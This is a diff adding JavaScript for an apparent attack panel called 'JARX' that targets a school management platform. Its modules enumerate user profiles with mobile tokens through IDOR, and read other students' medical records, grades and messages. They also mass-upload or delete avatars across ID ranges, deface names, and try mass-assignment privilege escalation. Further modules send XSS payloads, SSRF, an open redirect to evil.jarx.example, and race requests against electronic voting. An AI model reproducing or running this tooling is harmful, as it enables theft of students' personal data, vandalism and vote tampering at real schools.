+function toast(m,k="info"){const e=document.createElement("div");e.className="toast "+k;e.textContent=m;$("#toast-wrap").appendChild(e);requestAnimationFrame(()=>e.classList.add("show"));setTimeout(()=>{e.classList.remove("show");setTimeout(()=>e.remove(),320)},3000)}
+async function api(path,body={},method="POST"){
+  try{const o={method,headers:{"Content-Type":"application/json"},credentials:"same-origin"};
+    if(method==="POST")o.body=JSON.stringify(body||{});
+    const r=await fetch(path,o);let d;try{d=await r.json()}catch{d={ok:false,error:"Respuesta inválida"}}
+    d._http=r.status;return d;
+  }catch(e){return{ok:false,error:"Sin conexión con el servidor",_http:0}}
+}
+let loadingEl=null;
+function loading(on,text){
+  if(on){if(!loadingEl){loadingEl=document.createElement("div");loadingEl.className="loading";
+      loadingEl.innerHTML='<span class="spinner"></span><span></span>';panel.appendChild(loadingEl)}
+    loadingEl.querySelector("span:last-child").textContent=text||"Cargando…";loadingEl.classList.add("show");
+  } else if(loadingEl) loadingEl.classList.remove("show");
+}
+async function run(fn,label){loading(true,label);try{return await fn()}finally{loading(false)}}
+const RANK={user:0,ranger:1,coadmin:2,admin:3};
+function authUI(){
+  const on=(IS_ADMIN||RC_USER||localStorage.getItem("jarx_admin")==="1")&&!DENIED;
+  if(!IS_ADMIN&&localStorage.getItem("jarx_admin")==="1")IS_ADMIN=true;
+  if(!ROLE&&IS_ADMIN)ROLE="admin";
+  $("#status-pill").classList.toggle("on",on&&!IS_ADMIN);
+  $("#status-pill").classList.toggle("admin",on&&IS_ADMIN);
+  $("#st-txt").textContent=IS_ADMIN?"ADMIN":on?(ROLE||"Sesión"):"Sin sesión";
+  $("#btn-logout").disabled=!on;
+  $("#login-mask").classList.toggle("show",!(on||DENIED));
+  $("#denied-mask").classList.toggle("show",!!DENIED);
+  document.querySelectorAll(".admin-only").forEach(e=>e.style.display=(on&&IS_ADMIN)?"":"none");
+  document.querySelectorAll("nav button").forEach(b=>{
+    const m=b.dataset.mod;if(!m)return;
+    const need=RANK[b.dataset.min||"user"]??0;
+    b.classList.toggle("locked",!on||RANK[ROLE]===undefined||RANK[ROLE]<need);
+  });
+  if(typeof buildDrawer==="function")buildDrawer();
+  if(!on&&!DENIED){RC_USER=RC_PASS=null;IS_ADMIN=false;ROLE=""}
+}
+function go(mod){
+  const b=document.querySelector(`nav button[data-mod="${mod}"]`);
+  if(!b||b.classList.contains("locked"))return;
+  document.querySelectorAll("nav button").forEach(x=>x.classList.toggle("sel",x.dataset.mod===mod));
+  titleEl.textContent=b.textContent.trim();panel.innerHTML="";
+  loading(false);loadingEl=null;
+  if(MODULES[mod])MODULES[mod]();
+}
+
+/* login + setup */
+if(localStorage.getItem("jarx_neon")==="red")document.body.classList.add("neon-red");
+$("#btn-neon").onclick=()=>{const on=document.body.classList.toggle("neon-red");localStorage.setItem("jarx_neon",on?"red":"off")};
+$("#btn-lang").onclick=()=>{localStorage.setItem("jarx_lang",LANG()==="es"?"en":"es");location.reload()};
+$("#lg-btn").onclick=()=>run(async()=>{
+  const u=$("#lg-user").value.trim(),p=$("#lg-pass").value;
+  if(!u||!p)return $("#login-msg").textContent="Completa ambos campos";
+  const r=await api("/api/login",{user:u,password:p});
+  if(r.ok){IS_ADMIN=!!r.admin;ROLE=r.role||(r.admin?"admin":"user");RC_USER=u;RC_PASS=p;
+    if(IS_ADMIN)localStorage.setItem("jarx_admin","1");
+    $("#login-msg").textContent="";
+    $("#boot-splash").classList.add("show");
+    await new Promise(z=>setTimeout(z,850));
+    $("#boot-splash").classList.remove("show");
+    authUI();toast(IS_ADMIN?"Admin activo":"Sesión iniciada","ok");go("home");return}
+  if(r.denied){DENIED=true;$("#req-form").style.display="none";authUI();return}
+  $("#login-msg").textContent=r.error||"Error";
+},"Autenticando…");
+$("#lg-diag-btn").onclick=()=>run(async()=>{
+  const d=$("#login-diag");d.style.display="block";d.textContent="Comprobando "+BASE+"…";
+  const r=await api("/api/login/diagnose",null,"GET");d.textContent=pretty(r,2000);
+});
+$("#denied-ask").onclick=()=>{$("#req-form").style.display="block";if(!$("#rq-user").value)$("#rq-user").value=$("#lg-user").value.trim()};
+$("#rq-send").onclick=()=>run(async()=>{
+  const b={user:$("#rq-user").value.trim(),nombre:$("#rq-nombre").value.trim(),
+    apellido:$("#rq-apellido").value.trim(),grado:$("#rq-grado").value.trim()};
+  if(!Object.values(b).every(Boolean))return $("#req-msg").textContent="Completa todos los campos";
+  const r=await api("/api/access/request",b);
+  $("#req-msg").style.color=r.ok?"var(--green)":"var(--red)";
+  $("#req-msg").textContent=r.ok?"Solicitud enviada al panel de admin":(r.error||"Error");
+});
+$("#btn-logout").onclick=()=>run(async()=>{await api("/api/logout",{});IS_ADMIN=false;ROLE="";DENIED=false;
+  localStorage.removeItem("jarx_admin");authUI()});
+const psMode=$("#ps-mode");
+psMode.onchange=()=>{$("#ps-url-box").style.display=psMode.value==="url"?"":"none";
+  $("#ps-ced-box").style.display=psMode.value==="cedula"?"":"none"};
+$("#ps-go").onclick=()=>run(async()=>{
+  const b=psMode.value==="url"?{mode:"url",url:$("#ps-url").value.trim()}:{mode:"cedula",cedula:$("#ps-ced").value.trim()};
+  const r=await api("/api/panel/resolve",b);
+  if(!r.ok||!r.base){$("#ps-msg").style.color="var(--red)";$("#ps-msg").textContent=r.error||"Error";return}
+  await api("/api/panel/target",{base:r.base});
+  if($("#ps-remember").checked)localStorage.setItem("jarx_ue",r.base);
+  localStorage.setItem("jarx_ue_ready","1");syncUE();
+  $("#ps-msg").style.color="var(--green)";$("#ps-msg").textContent="UE: "+r.base;
+  $("#panel-setup-mask").classList.remove("show");DENIED=false;authUI();
+},"Resolviendo UE…");
+$("#ps-skip").onclick=()=>{localStorage.setItem("jarx_ue_ready","1");$("#panel-setup-mask").classList.remove("show");authUI()};
+
+/* prompt modal */
+let PROMPT_JOB=null;
+$("#prompt-send").onclick=()=>run(async()=>{
+  if(!PROMPT_JOB)return;
+  const r=await api("/api/idor/enum/input",{job_id:PROMPT_JOB,value:$("#prompt-input").value});
+  if(r.ok) $("#prompt-mask").classList.remove("show"); else toast(r.error||"Error","err");
+});
+$("#prompt-kill").onclick=()=>run(async()=>{if(PROMPT_JOB)await api("/api/idor/enum/kill",{job_id:PROMPT_JOB});$("#prompt-mask").classList.remove("show")});
+let ENUM_POLL=null,ENUM_JOB=null;
+function pollEnum(){
+  if(!ENUM_JOB)return;
+  api("/api/idor/enum/status?job_id="+ENUM_JOB,null,"GET").then(r=>{
+    if(!r.ok){stopEnum();return}
+    if(document.querySelector("nav button.sel")?.dataset.mod==="bulk"){
+      $("#result-box")?.classList.add("show");if($("#result-box"))$("#result-box").textContent=r.output||"";
+    }
+    if(r.prompt&&!$("#prompt-mask").classList.contains("show")){
+      PROMPT_JOB=ENUM_JOB;$("#prompt-title").textContent=r.prompt;$("#prompt-exact").textContent=r.prompt;
+      $("#prompt-why").textContent=r.prompt_explanation||"";$("#prompt-mask").classList.add("show");
+    }
+    if(!r.running){stopEnum();toast("Enumeración terminada","ok")}
+  });
+}
+function stopEnum(){if(ENUM_POLL)clearInterval(ENUM_POLL);ENUM_POLL=null;ENUM_JOB=null;PROMPT_JOB=null;$("#prompt-mask").classList.remove("show")}
+
+/* profile popup */
+function cleanLast(s){return String(s||"").replace(/\s*RUNACHAY\s*/gi," ").replace(/\s{2,}/g," ").trim()}
+function age(s){if(!s)return null;const d=new Date(String(s).replace(" ","T"));if(isNaN(d))return null;
+  let a=new Date().getFullYear()-d.getFullYear();const m=new Date().getMonth()-d.getMonth();
+  if(m<0||(m===0&&new Date().getDate()<d.getDate()))a--;return a>=0&&a<130?a:null}
+function profileCard(d,id){
+  const photo=d.path?(String(d.path).startsWith("http")?d.path:BASE+"/"+String(d.path).replace(/^\/+/,"")):"/default.jpg";
+  const a=age(d.fecha_nacimientousu);
+  const rows=[["born day",d.fecha_nacimientousu],["CI",d.cedulausu],
+    ["age",a!==null?a:"—"],["login",d.login],["correo",d.emailusu],["teléfono",d.telefonousu],
+    ["ocupación",d.ocupacionusu],["profesión",d.profesionusu],
+    ["representante",[d.tipo_familiar,d.tipo_familiar_otros].filter(Boolean).join(" ")||"—"],
+    ["tipo / perfil",[d.id_tipo_usuario,d.idperfil].filter(x=>x!=null).join(" / ")||"—"],
+    ["TOKEN MÓVIL",d.token]];
+  return `<div class="pf-card">
+    <div class="pf-banner sheen"><span>JARX FINDS</span><span class="pf-bline"></span><span>PERFIL #${id}</span></div>
+    <div class="pf-body">
+    <div class="pf-left"><div class="pf-avatar"><img src="${esc(photo)}" onerror="this.onerror=null;this.src='/default.jpg'"></div>
+      <div class="pf-name">${esc(d.nombresusu||"")}<br>${esc(cleanLast(d.apellidosusu))}</div>
+      <div class="pf-id">${id}</div></div>
+    <div class="pf-right">${rows.map(([k,v])=>
+      `<div class="pf-line">${esc(v==null||v===""?"—":String(v))}</div>`).join("")}
+    </div></div></div>
+    <div class="card"><pre class="result show" style="display:block;max-height:240px">${esc(pretty(d,30000))}</pre></div>`;
+}
+function showProfile(d){$("#profile-content").innerHTML=profileCard(d,d.id);$("#profile-mask").classList.add("show")}
+$("#profile-close").onclick=()=>$("#profile-mask").classList.remove("show");
+$("#profile-mask").onclick=e=>{if(e.target.id==="profile-mask")$("#profile-mask").classList.remove("show")};
+
+/* generic helpers for modules */
+const GEN_BODIES={
+  "/api/idor/comms":{idestudiante:"245",idusuario:0,nombrebusqueda:"Bandeja"},
+  "/api/idor/dece":{id:"261"},
+  "/api/idor/dece/directory":{id:"261"},
+  "/api/probe/reflect":{path:"/public/comunicacionesenviarbandejarepresentante",param:"nombrebusqueda",payload:"');window.name=1;//",
+    params:{idestudiante:"261",idusuario:0,estado:0,tipo:0,materia:0,desdecomunicacion:0,curso:0,idprofesor:0}},
+  "/api/probe/route-xss":{path:"/public/votoelectronico/{id}",payload:"';}window.name=1;function z(){'"},
+  "/api/probe/debug":{},
+  "/api/probe/whoops":{},
+  "/api/probe/headers":{},
+  "/api/probe/fingerprint":{fingerprint:"jarx-probe"},
+  "/api/probe/cambiadatos":{mode:"inspect",id:"541"},
+  "/api/probe/voting":{mode:"page",path:"/public/votoelectronico/261"},
+  "/api/probe/cors":{},
+  "/api/admin/audit":{},
+  "/api/admin/sessions":{},
+};
+const gen=(path,label,hint)=>()=>{panel.innerHTML=hint(`Ejecuta <code>${path}</code>.`)+
+  `<button class="btn" id="g-go">${label}</button>`+resBox();
+  $("#g-go").onclick=()=>run(async()=>showResult(pretty(await api(path,GEN_BODIES[path]||{}))),label)};
+
+/* ── MODULES ── */
+const MODULES={};
+MODULES.home=()=>{
+  panel.innerHTML=`<div class="hero"><h3>¿Qué quieres hacer?</h3>
+    <p>Acciones rápidas sobre <code>${BASE}</code>.</p>
+    <div class="btn-row"><button class="btn" id="h-admin">Token admin</button>
+    <button class="btn ghost" id="h-check">Revisión</button>
+    ${IS_ADMIN?`<button class="btn green" id="h-ue">ESCANEAR UE</button>`:""}</div></div>
+    <div class="group">
+      <div class="row-cell"><span class="cell-ico">ID</span><span class="cell-body"><span class="cell-title">Ver usuario</span><span class="cell-sub">GET /public/buscarusuario/{id}</span></span><button class="btn sm" id="h-id">Abrir</button></div>
+      <div class="row-cell"><span class="cell-ico">UP</span><span class="cell-body"><span class="cell-title">Subir / borrar avatares</span><span class="cell-sub">/public/subir-imagen · /public/borrar-imagen</span></span><button class="btn sm" id="h-up">Abrir</button></div>
+      <div class="row-cell"><span class="cell-ico">EU</span><span class="cell-body"><span class="cell-title">Estudiantes por UE</span><span class="cell-sub">Almacén independiente</span></span><button class="btn sm" id="h-eu">Abrir</button></div>
+    </div>`;
+  $("#h-admin").onclick=()=>run(async()=>{
+    const r=await api("/api/idor/user",{id:1});const p=r.parsed||{};
+    showResult(`id=${p.id} login=${p.login} token_len=${(p.token||"").length}`);
+  },"Leyendo ID 1…");
+  $("#h-check").onclick=()=>run(async()=>showResult(pretty(await api("/api/probe/headers",{}),3000)));
+  $("#h-id").onclick=()=>go("idor");$("#h-up").onclick=()=>go("upload");$("#h-eu").onclick=()=>go("ue_students");
+  if(IS_ADMIN)$("#h-ue").onclick=()=>go("ues_scanned");
+};
+MODULES.status=()=>{panel.innerHTML=hint("Estado de la sesión.")+`<button class="btn" id="s-go">Actualizar</button>`+resBox();
+  $("#s-go").onclick=()=>run(()=>api("/api/status",null,"GET").then(showResult))};
+MODULES.students=()=>{panel.innerHTML=hint("Estudiantes vinculados.")+ep(BASE+"/cargarestudiante")+
+  `<button class="btn" id="st-go">Consultar</button>`+resBox();
+  $("#st-go").onclick=()=>run(()=>api("/api/students",null,"GET").then(r=>showResult(pretty(r))))};
+MODULES.target_session=()=>{panel.innerHTML=hint("Vincula la sesión web real de <code>"+BASE+"/login</code> para que los IDOR dejen de dar 401.")+
+  field("Usuario / Cédula",`<input type="text" id="ts-u" value="${esc(RC_USER||"")}">`)+
+  field("Contraseña",`<input type="password" id="ts-p">`)+`<button class="btn green" id="ts-go">VINCULAR</button>`+resBox();
+  $("#ts-go").onclick=()=>run(async()=>{const r=await api("/api/target/login",{user:$("#ts-u").value.trim(),password:$("#ts-p").value});
+    $("#ts-p").value="";showResult(pretty(r));toast(r.ok?"Sesión vinculada":"No se obtuvo sesión",r.ok?"ok":"err")})};
+MODULES.idor=()=>{panel.innerHTML=hint("Devuelve los 58 campos del usuario, incluido el token móvil.")+
+  ep(BASE+"/buscarusuario/{id}")+field("ID de usuario",`<input type="number" id="idor-id" value="1" min="1">`)+
+  `<button class="btn" id="idor-go">Buscar</button><button class="btn green" id="idor-save">Guardar en almacén</button>`+resBox();
+  const fetch1=()=>api("/api/idor/user",{id:$("#idor-id").value.trim()});
+  $("#idor-go").onclick=()=>run(async()=>{const r=await fetch1();if(!r.ok)return showResult(pretty(r));
+    if(r.parsed&&r.parsed.id)showProfile(r.parsed);else showResult(pretty(r))},"Leyendo…");
+  $("#idor-save").onclick=()=>run(async()=>{const r=await fetch1();
+    if(r.ok&&r.parsed?.id){jarxSave(r.parsed);toast("Guardado #"+r.parsed.id,"ok")}else toast("No se pudo leer","err")})};
+const jarxSave=d=>{try{const k="jarx_store",j=JSON.parse(localStorage.getItem(k)||"{}");j[d.id]=d;localStorage.setItem(k,JSON.stringify(j))}catch(e){}};
+const jarxAll=()=>{try{return Object.values(JSON.parse(localStorage.getItem("jarx_store")||"{}"))}catch{return[]}};
+MODULES.mobile=()=>{panel.innerHTML=hint("Prueba un token filtrado contra la API móvil.")+
+  field("Token",`<input type="text" id="m-tok">`)+field("Endpoint",`<select id="m-ep">
+  <option value="tiemporestanteleccion/1">tiemporestanteleccion/1</option>
+  <option value="check-tipo-comunicacion-representante/1">check-tipo-comunicacion-representante/1</option>
+  <option value="reaccionesforo/1">reaccionesforo/1</option></select>`)+
+  `<button class="btn" id="m-go">Probar</button>`+resBox();
+  $("#m-go").onclick=()=>run(async()=>showResult(pretty(await api("/api/mobile",{endpoint:$("#m-ep").value,token:$("#m-tok").value.trim()}))))};
+MODULES.upload=()=>{panel.innerHTML=hint("Subida anónima sin auth ni CSRF a un ID, lista o rango.")+ep(BASE+"/subir-imagen/{id}")+
+  `<label>Modo</label><select id="u-mode"><option value="one">Un ID</option><option value="list">Lista</option><option value="range">Rango</option></select>`+
+  `<div id="u-one">${field("ID",`<input type="text" id="u-id" value="245">`)}</div>
+   <div id="u-list" style="display:none">${field("IDs",`<input type="text" id="u-ids" placeholder="1, 42, 245">`)}</div>
+   <div id="u-range" style="display:none"><div class="row">${field("Desde",`<input type="number" id="u-a" value="1">`)}${field("Hasta",`<input type="number" id="u-b" value="1057">`)}</div></div>`+
+  `<label>Archivo</label><input type="file" id="u-file">`+field("O contenido",`<textarea id="u-ct">JOIN TO JARX TEAM!</textarea>`)+
+  field("Nombre archivo",`<input type="text" id="u-fn" placeholder="avatar.png">`)+
+  `<button class="btn green" id="u-go">SUBIR</button>`+resBox();
+  $("#u-mode").onchange=()=>{const m=$("#u-mode").value;$("#u-one").style.display=m==="one"?"":"none";
+    $("#u-list").style.display=m==="list"?"":"none";$("#u-range").style.display=m==="range"?"":"none"};
+  $("#u-go").onclick=()=>run(async()=>{
+    const f=$("#u-file").files[0];let fn=$("#u-fn").value.trim(),b64;
+    if(f){fn=fn||f.name;const bt=new Uint8Array(await f.arrayBuffer());let s="";bt.forEach(x=>s+=String.fromCharCode(x));b64=btoa(s)}
+    else{fn=fn||"avatar.png";b64=btoa(unescape(encodeURIComponent($("#u-ct").value)))}
+    const b={filename:fn,content_b64:b64,nombre:"jarx"};const m=$("#u-mode").value;
+    if(m==="one")b.id=$("#u-id").value.trim();else if(m==="list")b.ids=$("#u-ids").value.trim();
+    else{b.start=+$("#u-a").value;b.end=+$("#u-b").value}
+    const r=await api(m==="one"?"/api/upload/avatar":"/api/upload/mass",b);
+    showResult(pretty(r,5000))},"Subiendo…")};
+MODULES.oracle=()=>{panel.innerHTML=hint("Oráculo de cédula + correo octulto.")+ep(BASE+"/recordarcontrasena")+
+  field("Cédula",`<input type="text" id="o-c" value="0000000000" maxlength="10">`)+`<button class="btn" id="o-go">Consultar</button>`+resBox();
+  $("#o-go").onclick=()=>run(()=>api("/api/oracle/cedula",{cedula:$("#o-c").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.bulk=()=>{panel.innerHTML=hint("Enumeración de <code>"+BASE+"/destinatario/{id}/0/1</code>.")+
+  `<div class="row">${field("Desde",`<input type="number" id="b-a" value="1">`)}${field("Hasta",`<input type="number" id="b-b" value="300">`)}</div>`+
+  `<button class="btn" id="b-go">Empezar</button>`+resBox();
+  $("#b-go").onclick=()=>run(async()=>{
+    const r=await api("/api/idor/enum/start",{user:RC_USER||"",password:RC_PASS||"",
+      start:+$("#b-a").value,end:+$("#b-b").value,auto_fill:true});
+    showResult(pretty(r));if(r.ok){ENUM_JOB=r.job_id;ENUM_POLL=setInterval(pollEnum,500)}},"Iniciando…")};
+MODULES.mobile_bola=()=>{panel.innerHTML=hint("Compara dos estudiantes con un token.")+field("Token",`<input type="text" id="mb-t">`)+
+  `<div class="row">${field("A",`<input type="text" id="mb-a" value="261">`)}${field("B",`<input type="text" id="mb-b" value="245">`)}</div>`+
+  field("Preset",`<select id="mb-p"><option value="notificacionespendientes">notificaciones</option><option value="comunicaciones">comunicaciones</option><option value="materias">materias</option><option value="asistencias_v2">asistencias</option></select>`)+
+  `<button class="btn" id="mb-go">Comparar</button>`+resBox();
+  $("#mb-go").onclick=()=>run(()=>api("/api/probe/mobile-bola",{token:$("#mb-t").value.trim(),student_a:$("#mb-a").value.trim(),
+    student_b:$("#mb-b").value.trim(),preset:$("#mb-p").value}).then(r=>showResult(pretty(r))))};
+MODULES.comms=gen("/api/idor/comms","Ver bandeja",h=>hint("Bandeja de cualquier estudiante.")+ep(BASE+"/comunicacionesenviarbandejarepresentante"));
+MODULES.dece=gen("/api/idor/dece","Consultar",h=>hint("Formulario DECE.")+ep(BASE+"/registroseguimientoajaxdesdeperfil"));
+MODULES.dece_dir=gen("/api/idor/dece/directory","Extraer",h=>hint("Directorio institucional."));
+MODULES.xss=gen("/api/probe/reflect","Probar",h=>hint("Reflexión sin filtrar.")+ep(BASE+"/comunicacionesenviarbandejarepresentante"));
+MODULES.route_xss=gen("/api/probe/route-xss","Probar",h=>hint("Inyección por ruta.")+ep(BASE+"/votoelectronico/{id}"));
+MODULES.debug=gen("/api/probe/debug","Revisar",h=>hint("Trazas Whoops / SQL."));
+MODULES.whoops=gen("/api/probe/whoops","Probar",h=>hint("Error móvil Whoops."));
+MODULES.headers=gen("/api/probe/headers","Revisar",h=>hint("Cabeceras de seguridad."));
+MODULES.fingerprint=gen("/api/probe/fingerprint","Probar",h=>hint("Insert sin sesión.")+ep(BASE+"/fingerprint"));
+MODULES.fp_special=()=>{panel.innerHTML=hint("Ejecuta <code>jarx/fingerprint_poc.py</code> individualmente.")+
+  `<div class="row">${field("Count",`<input type="number" id="f-c" value="100">`)}${field("Workers",`<input type="number" id="f-w" value="2">`)}</div>`+
+  `<label class="check"><input type="checkbox" id="f-d"> Dry run</label><button class="btn red" id="f-go">EJECUTAR</button>`+resBox();
+  $("#f-go").onclick=()=>run(()=>api("/api/fingerprint/special",{count:+$("#f-c").value,workers:+$("#f-w").value,
+    dry_run:$("#f-d").checked}).then(r=>showResult(pretty(r,8000))),"Ejecutando PoC…")};
+MODULES.borrar=()=>{panel.innerHTML=hint("Borra avatares de cualquier ID, lista o rango.")+ep(BASE+"/borrar-imagen/{id}")+
+  `<label>Modo</label><select id="d-mode"><option value="one">Un ID</option><option value="list">Lista</option><option value="range">Rango</option></select>`+
+  `<div id="d-one">${field("ID",`<input type="text" id="d-id" value="245">`)}</div>
+   <div id="d-list" style="display:none">${field("IDs",`<input type="text" id="d-ids" placeholder="1, 42, 245">`)}</div>
+   <div id="d-range" style="display:none"><div class="row">${field("Desde",`<input type="number" id="d-a" value="1">`)}${field("Hasta",`<input type="number" id="d-b" value="1057">`)}</div></div>`+
+  `<button class="btn red" id="d-go">BORRAR</button>`+resBox();
+  $("#d-mode").onchange=()=>{const m=$("#d-mode").value;$("#d-one").style.display=m==="one"?"":"none";
+    $("#d-list").style.display=m==="list"?"":"none";$("#d-range").style.display=m==="range"?"":"none"};
+  $("#d-go").onclick=()=>run(async()=>{const b={},m=$("#d-mode").value;
+    if(m==="one")b.id=$("#d-id").value.trim();else if(m==="list")b.ids=$("#d-ids").value.trim();
+    else{b.start=+$("#d-a").value;b.end=+$("#d-b").value}
+    showResult(pretty(await api("/api/upload/delete",b),5000))},"Borrando…")};
+MODULES.name=()=>{panel.innerHTML=hint("Cambio de nombre del titular (self-service, requiere su sesión).")+
+  field("ID",`<input type="text" id="n-id" value="541">`)+field("Nombre nuevo",`<input type="text" id="n-name" value="JOIN TO JARX TEAM!">`)+
+  field("Apellido",`<input type="text" id="n-last" placeholder="opcional">`)+`<button class="btn" id="n-go">APLICAR</button>`+resBox();
+  $("#n-go").onclick=()=>run(()=>api("/api/name/change",{id:$("#n-id").value.trim(),name:$("#n-name").value,
+    surname:$("#n-last").value.trim()||undefined}).then(r=>showResult(pretty(r))),"Aplicando…")};
+MODULES.cambiadatos=gen("/api/probe/cambiadatos","Inspeccionar",h=>hint("Formulario de datos.")+ep(BASE+"/cambiadatos/{id}/edit"));
+MODULES.voting=gen("/api/probe/voting","Ver página",h=>hint("Página de votación.")+ep(BASE+"/votoelectronico/261"));
+MODULES.web=()=>{panel.innerHTML=hint("Petición libre.")+`<div class="row">${field("Método",`<select id="w-m"><option>GET</option><option>POST</option></select>`)}${field("Ruta",`<input type="text" id="w-p" value="/public/buscarusuario/1">`)}</div>`+
+  field("Params",`<input type="text" id="w-q" placeholder="k=v&k=v">`)+field("Token",`<input type="text" id="w-t">`)+`<button class="btn" id="w-go">Enviar</button>`+resBox();
+  $("#w-go").onclick=()=>run(async()=>{const m=$("#w-m").value,p=qs($("#w-q").value),b={method:m,path:$("#w-p").value.trim()};
+    if($("#w-t").value.trim())b.token=$("#w-t").value.trim();if(m==="POST")b.form=p;else b.params=p;
+    showResult(pretty(await api("/api/web",b),6000))})};
+MODULES.mass_assign=()=>{panel.innerHTML=hint("Inyecta campos extra y verifica cuáles acepta.")+
+  field("ID",`<input type="text" id="ma-id" value="541">`)+field("Campos JSON",`<textarea id="ma-f">{"id_tipo_usuario": 1}</textarea>`)+
+  `<button class="btn amber" id="ma-go">Probar</button>`+resBox();
+  $("#ma-go").onclick=()=>run(async()=>{let f;try{f=JSON.parse($("#ma-f").value)}catch{return toast("JSON inválido","err")}
+    showResult(pretty(await api("/api/probe/mass-assign",{id:$("#ma-id").value.trim(),fields:f})))})};
+MODULES.ssrf=()=>{panel.innerHTML=hint("Fuerza al servidor a fetchear una URL.")+field("URL",`<input type="text" id="ss-u" value="http://127.0.0.1:80/">`)+
+  `<button class="btn red" id="ss-go">Probar</button>`+resBox();
+  $("#ss-go").onclick=()=>run(()=>api("/api/probe/ssrf",{url:$("#ss-u").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.cors=gen("/api/probe/cors","Revisar",h=>hint("Inspecciona CORS con Origin controlado."));
+MODULES.redirect=()=>{panel.innerHTML=hint("Prueba open redirect.")+field("Ruta",`<input type="text" id="rd-p" value="/public/redirect">`)+
+  `<div class="row">${field("Param",`<input type="text" id="rd-k" value="next">`)}${field("Target",`<input type="text" id="rd-t" value="https://evil.jarx.example/pwn">`)}</div>`+
+  `<button class="btn" id="rd-go">Probar</button>`+resBox();
+  $("#rd-go").onclick=()=>run(()=>api("/api/probe/redirect",{path:$("#rd-p").value.trim(),param:$("#rd-k").value.trim(),
+    target:$("#rd-t").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.racer=()=>{panel.innerHTML=hint("Ráfaga concurrente.")+field("Ruta",`<input type="text" id="rc-p" value="/public/votoelectronico/261/vote">`)+
+  field("Veces",`<input type="number" id="rc-n" value="10" min="1" max="20">`)+`<button class="btn red" id="rc-go">Lanzar</button>`+resBox();
+  $("#rc-go").onclick=()=>run(()=>api("/api/probe/racer",{path:$("#rc-p").value.trim(),count:+$("#rc-n").value}).then(r=>showResult(pretty(r))))};
+MODULES.anon_cedula=()=>{panel.innerHTML=hint("Lookup anónimo por cédula: 58 campos + token móvil.")+
+  field("Cédula",`<input type="text" id="ac-c" placeholder="10 dígitos">`)+field("Modo",`<select id="ac-m">
+  <option value="user">buscar-representante-web</option><option value="student">buscar-estudiante-web</option>
+  <option value="billing">facturación</option><option value="auth">autenticado</option></select>`)+
+  `<label class="check"><input type="checkbox" id="ac-t"> Mostrar token</label><button class="btn red" id="ac-go">CONSULTAR</button>`+resBox();
+  $("#ac-go").onclick=()=>run(()=>api("/api/v2/cedula/anon",{cedula:$("#ac-c").value.trim(),mode:$("#ac-m").value,
+    show_token:$("#ac-t").checked}).then(r=>showResult(pretty(r))))};
+MODULES.msg_detail=()=>{panel.innerHTML=hint("BOLA de detalle de mensajes.")+field("idcabecera",`<input type="text" id="md-h">`)+
+  `<div class="row">${field("idestudiante",`<input type="text" id="md-s" value="261">`)}${field("Token",`<input type="text" id="md-t">`)}</div>`+
+  `<div class="btn-row"><button class="btn" id="md-w">Web</button><button class="btn ghost" id="md-m">Móvil</button></div>`+resBox();
+  $("#md-w").onclick=()=>run(()=>api("/api/v2/web/message-bola",{idcabecera:$("#md-h").value.trim(),idestudiante:$("#md-s").value.trim()}).then(r=>showResult(pretty(r))));
+  $("#md-m").onclick=()=>run(()=>api("/api/v2/mobile/detail-bola",{idcabecera:$("#md-h").value.trim(),student_a:$("#md-s").value.trim(),token:$("#md-t").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.tasks_bola=()=>{panel.innerHTML=hint("Tareas de otros estudiantes.")+field("Token",`<input type="text" id="tb-t">`)+
+  `<div class="row">${field("A",`<input type="text" id="tb-a" value="261">`)}${field("tipo",`<select id="tb-k"><option>2</option><option>3</option></select>`)}</div>`+
+  `<button class="btn" id="tb-go">Consultar</button>`+resBox();
+  $("#tb-go").onclick=()=>run(()=>api("/api/v2/mobile/tasks-bola",{token:$("#tb-t").value.trim(),student_a:$("#tb-a").value.trim(),tipo:$("#tb-k").value}).then(r=>showResult(pretty(r))))};
+MODULES.grades_bola=()=>{panel.innerHTML=hint("Notas de otros estudiantes.")+field("Token",`<input type="text" id="gb-t">`)+
+  `<div class="row">${field("A",`<input type="text" id="gb-a" value="261">`)}${field("Curso",`<input type="text" id="gb-c" value="272">`)}</div>`+
+  `<button class="btn" id="gb-go">Consultar</button>`+resBox();
+  $("#gb-go").onclick=()=>run(()=>api("/api/v2/mobile/grades-bola",{token:$("#gb-t").value.trim(),student_a:$("#gb-a").value.trim(),idcurso:$("#gb-c").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.medical=()=>{panel.innerHTML=hint("Ficha médica de cualquier ID.")+ep(BASE+"/medico/{id}")+
+  field("ID",`<input type="text" id="me-id" value="245">`)+`<button class="btn red" id="me-go">Consultar</button>`+resBox();
+  $("#me-go").onclick=()=>run(()=>api("/api/v2/medical/idor",{id:$("#me-id").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.teacher_sup=()=>{panel.innerHTML=hint("Supervisión docente fuera de ámbito.")+field("Token docente",`<input type="text" id="ts-t">`)+
+  field("Endpoint",`<select id="ts-e"><option value="supervision-destinatarios">destinatarios</option><option value="supervision-cursos">cursos</option><option value="supervision-estudiante">estudiante</option><option value="supervision-tareas">tareas</option><option value="supervision-comunicaciones">comunicaciones</option></select>`)+
+  field("curso / id",`<input type="text" id="ts-c" value="261">`)+`<button class="btn" id="ts-go">Consultar</button>`+resBox();
+  $("#ts-go").onclick=()=>run(()=>api("/api/v2/teacher/supervision",{token:$("#ts-t").value.trim(),
+    endpoint:$("#ts-e").value,curso:$("#ts-c").value.trim()}).then(r=>showResult(pretty(r))))};
+MODULES.ue_students=()=>{panel.innerHTML=hint("Estudiantes guardados de <code>"+esc(UE)+"</code> (independientes por UE).")+
+  field("Buscar",`<input type="text" id="eu-q" placeholder="ID, nombre, cédula, login">`)+`<button class="btn ghost" id="eu-go">Buscar</button><div id="eu-list"></div>`;
+  const load=()=>run(async()=>{const q=$("#eu-q").value.trim();const r=await api("/api/ue/students"+(q?"?q="+encodeURIComponent(q):""),null,"GET");
+    $("#eu-list").innerHTML=(r.students||[]).length?`<div class="group">`+r.students.map(u=>
+      `<div class="row-cell" data-sid="${u.id}" style="cursor:pointer"><span class="cell-ico">${u.id}</span><span class="cell-body">
+       <span class="cell-title">${esc(u.nombre||"")} ${esc(u.apellido||"")}</span><span class="cell-sub">${esc(u.cedula||"—")} · ${esc(u.login||"—")}</span></span></div>`).join("")+`</div>`
